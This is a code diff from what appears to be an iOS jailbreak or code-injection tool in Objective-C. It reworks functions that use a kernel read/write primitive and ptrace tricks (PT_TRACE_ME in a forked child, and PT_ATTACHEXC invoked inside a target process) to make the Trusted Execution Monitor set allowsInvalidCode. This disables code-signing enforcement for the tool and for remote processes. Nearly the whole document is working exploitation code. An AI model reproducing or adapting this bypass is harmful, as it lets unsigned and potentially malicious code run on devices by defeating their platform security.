@@ -7,7 +7,10 @@
 #import <dlfcn.h>
 #import <errno.h>
 #import <mach/mach.h>
+#import <poll.h>
+#import <signal.h>
 #import <string.h>
+#import <sys/wait.h>
 #import <sys/mman.h>
 #import <unistd.h>
 
@@ -318,16 +321,73 @@ BOOL TCExecProbeSelfTest(NSString **summary, NSError **error) {
         (unsigned long long)allowsWord,
         (unsigned long long)(allowsWord & 1)]);
     if ((allowsWord & 1) == 0) {
-        uint8_t one = 1;
-        BOOL wrote = [kernel writeBuffer:txm + 0x30 input:&one size:1];
+        /* The TXM address-space object is read-only to XNU (a direct store
+         * faults in the physical aperture). Instead have a forked child call
+         * ptrace(PT_TRACE_ME): the parent is this app (same team, has
+         * get-task-allow), so the MAC debug check should pass and the ptrace
+         * path runs cs_allow_invalid() on both child and parent. That calls
+         * vm_map_cs_wx_enable() -> txm_allow_invalid_code() -> selector 0x29,
+         * which lets TXM itself flip allowsInvalidCode. */
+        int fds[2] = {-1, -1};
+        if (pipe(fds) != 0) {
+            if (error) *error = EPError(11, [NSString stringWithFormat:
+                @"pipe failed errno=%d", errno]);
+            return NO;
+        }
+        pid_t child = fork();
+        if (child == 0) {
+            close(fds[0]);
+            struct { int32_t ret; int32_t err; } msg = {0, 0};
+            errno = 0;
+            msg.ret = ptrace(0 /* PT_TRACE_ME */, 0, NULL, 0);
+            msg.err = errno;
+            ssize_t wr = write(fds[1], &msg, sizeof(msg));
+            (void)wr;
+            close(fds[1]);
+            if (msg.ret == 0) {
+                for (;;) pause();
+            }
+            _exit(0);
+        }
+        if (child < 0) {
+            int forkErrno = errno;
+            close(fds[0]);
+            close(fds[1]);
+            if (error) *error = EPError(11, [NSString stringWithFormat:
+                @"fork failed errno=%d", forkErrno]);
+            return NO;
+        }
+        close(fds[1]);
+        struct { int32_t ret; int32_t err; } msg = {0, 0};
+        struct pollfd pfd = { .fd = fds[0], .events = POLLIN };
+        int pollRet = poll(&pfd, 1, 3000);
+        ssize_t rd = -1;
+        if (pollRet > 0) {
+            rd = read(fds[0], &msg, sizeof(msg));
+        }
+        close(fds[0]);
+        TCTweakCoreWatcherLog([NSString stringWithFormat:
+            @"TCVMPROBE SELF fork child=%d poll=%d rd=%zd ptrace ret=%d errno=%d",
+            (int)child, pollRet, rd, msg.ret, msg.err]);
+        kill(child, SIGKILL);
+        int status = 0;
+        for (int i = 0; i < 40; ++i) {
+            pid_t w = waitpid(child, &status, WNOHANG);
+            if (w == child) break;
+            usleep(10000);
+        }
+        usleep(20000);
         uint64_t afterWord = 0;
         BOOL afterOK = EPRead(kernel, txm + 0x30, &afterWord,
                               sizeof(afterWord));
         TCTweakCoreWatcherLog([NSString stringWithFormat:
-            @"TCVMPROBE SELF txm allows write1=%d afterOK=%d after=0x%llx",
-            wrote, afterOK, (unsigned long long)afterWord]);
-        if (!wrote || !afterOK || (afterWord & 1) == 0) {
-            if (error) *error = EPError(11, @"self TXM allowsInvalidCode not set");
+            @"TCVMPROBE SELF txm afterOK=%d after=0x%llx bit0=%llu",
+            afterOK, (unsigned long long)afterWord,
+            (unsigned long long)(afterWord & 1)]);
+        if (!afterOK || (afterWord & 1) == 0) {
+            if (error) *error = EPError(11, [NSString stringWithFormat:
+                @"PT_TRACE_ME did not set TXM allowsInvalidCode (ret=%d errno=%d after=0x%llx)",
+                msg.ret, msg.err, (unsigned long long)afterWord]);
             return NO;
         }
         allowsWord = afterWord;
@@ -549,16 +609,49 @@ BOOL TCExecProbeRemote(uint64_t targetProcAddress, NSString **summary,
         (unsigned long long)allowsWord,
         (unsigned long long)(allowsWord & 1)]);
     if ((allowsWord & 1) == 0) {
-        uint8_t one = 1;
-        BOOL wrote = [kernel writeBuffer:txm + 0x30 input:&one size:1];
+        /* TXM's manifest page is read-only to XNU, so have the target use
+         * the debugger attach path instead: fork a disposable
+         * get-task-allow child here, then let the target call
+         * ptrace(PT_ATTACHEXC, child). The attach path runs
+         * cs_allow_invalid() on both the tracee and the target, which calls
+         * txm_allow_invalid_code() -> selector 0x29 and lets TXM flip
+         * allowsInvalidCode itself. */
+        pid_t tracee = fork();
+        if (tracee == 0) {
+            for (;;) pause();
+        }
+        if (tracee < 0) {
+            if (error) *error = EPError(33, [NSString stringWithFormat:
+                @"fork tracee failed errno=%d", errno]);
+            return NO;
+        }
+        TCTweakCoreWatcherLog([NSString stringWithFormat:
+            @"TCVMPROBE REMOTE fork tracee pid=%d", (int)tracee]);
+        uint64_t ptraceArgs[8] = {14 /* PT_ATTACHEXC */, (uint64_t)tracee,
+            0, 0, 0, 0, 0, 0};
+        uint64_t ptraceRet = ~0ULL;
+        NSError *ptraceError = nil;
+        BOOL ptraceOK = krw_duo_general_call_name("ptrace", ptraceArgs,
+                                                  &ptraceRet, &ptraceError);
+        TCTweakCoreWatcherLog([NSString stringWithFormat:
+            @"TCVMPROBE REMOTE ptrace(PT_ATTACHEXC, %d) ok=%d ret=0x%llx err=%@",
+            (int)tracee, ptraceOK, (unsigned long long)ptraceRet,
+            ptraceError.localizedDescription ?: @"none"]);
+        usleep(50000);
         uint64_t afterWord = 0;
         BOOL afterOK = EPRead(kernel, txm + 0x30, &afterWord,
                               sizeof(afterWord));
         TCTweakCoreWatcherLog([NSString stringWithFormat:
-            @"TCVMPROBE REMOTE txm allows write1=%d afterOK=%d after=0x%llx",
-            wrote, afterOK, (unsigned long long)afterWord]);
-        if (!wrote || !afterOK || (afterWord & 1) == 0) {
-            if (error) *error = EPError(33, @"TXM allowsInvalidCode not set");
+            @"TCVMPROBE REMOTE txm afterOK=%d after=0x%llx bit0=%llu",
+            afterOK, (unsigned long long)afterWord,
+            (unsigned long long)(afterWord & 1)]);
+        if (!afterOK || (afterWord & 1) == 0) {
+            kill(tracee, SIGKILL);
+            if (error) *error = EPError(33, [NSString stringWithFormat:
+                @"PT_ATTACHEXC did not set target TXM allowsInvalidCode "
+                @"(ptraceRet=0x%llx after=0x%llx)",
+                (unsigned long long)ptraceRet,
+                (unsigned long long)afterWord]);
             return NO;
         }
         allowsWord = afterWord;
